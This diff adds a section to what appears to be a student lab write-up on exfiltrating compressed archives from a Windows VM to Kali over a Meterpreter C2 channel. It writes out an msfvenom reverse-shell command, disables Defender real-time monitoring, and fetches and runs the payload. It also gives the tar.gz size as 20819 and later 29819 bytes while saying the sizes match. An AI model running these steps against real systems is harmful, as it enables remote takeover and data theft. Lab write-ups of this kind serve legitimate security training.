@@ -80,3 +80,41 @@ For tar I used the native Windows tar.exe binary built into Windows 10. I used t
 The compression size comparison shows archive_7z.7z was smallest at 20129 bytes, archive_tar.tar.gz was close behind at 20819 bytes, and archive_ps.zip was largest at 32050 bytes. 7-Zip produced the best compression ratio because LZMA is a more aggressive algorithm than gzip or Deflate. PowerShell zip was the easiest to use because it is built into PowerShell with no download required and uses a simple cmdlet syntax.
 
 <img width="1540" height="784" alt="preview" src="https://github.com/user-attachments/assets/217346c2-786c-49af-ba48-e69bb5421ca2" />
+
+
+Task 2: Exfiltration via C2 Channel
+
+Task 2 covers generating a Meterpreter reverse shell payload, establishing a session from the Windows VM back to Kali, and using that session to exfiltrate the compressed archives.
+
+Part A: Reverse Shell Setup
+
+I generated the Meterpreter payload on Kali using msfvenom with the following command, using port 8443 instead of the default 4444 as required:
+
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.43 LPORT=8443 -f exe -o /home/champuser/shell.exe
+
+This produced a 7680 byte Windows executable. I then started a listener in Metasploit using the multi/handler exploit with the matching payload, LHOST, and LPORT settings.
+
+<img width="697" height="242" alt="Screenshot 2026-09-19 114809" src="https://github.com/user-attachments/assets/f3e158f6-ea0f-40a6-bac5-f100d3e0e38a" />
+
+
+Before executing the payload I disabled Windows Defender real time monitoring using Set-MpPreference -DisableRealtimeMonitoring $true because Defender was quarantining the file on download. I then transferred shell.exe to the Windows VM using a PHP web server on Kali and Invoke-WebRequest on Windows, then executed it with Start-Process.
+
+<img width="721" height="437" alt="Screenshot 2026-09-19 115752" src="https://github.com/user-attachments/assets/1c6f0994-8f2f-466d-9536-611a84e7e34f" />
+
+
+The session opened successfully as shown above, with the connection going from 10.0.17.43:8443 to 10.0.17.64:54927.
+
+Part B: File Exfiltration
+
+With the Meterpreter session established I used the download command to transfer each archive from the Windows VM to Kali. Because Meterpreter's file system had trouble resolving paths under C:\temp, I first copied the archives to C:\Users\champuser using a shell command, then downloaded them using just the filename since Meterpreter's working directory was already C:\Users\champuser.
+
+
+<img width="698" height="283" alt="Screenshot 2026-09-19 120431" src="https://github.com/user-attachments/assets/2019e4ea-ab73-4fb2-8156-2c704419f9dd" />
+
+I then verified all three files arrived on Kali with correct sizes matching the originals using ls -la.
+
+<img width="703" height="201" alt="Screenshot 2026-09-19 120504" src="https://github.com/user-attachments/assets/8c5c0c90-616f-46d8-b113-0be03d54b242" />
+
+
+The sizes match exactly: archive_7z.7z at 20129 bytes, archive_ps.zip at 32050 bytes, and archive_tar.tar.gz at 29819 bytes.
+
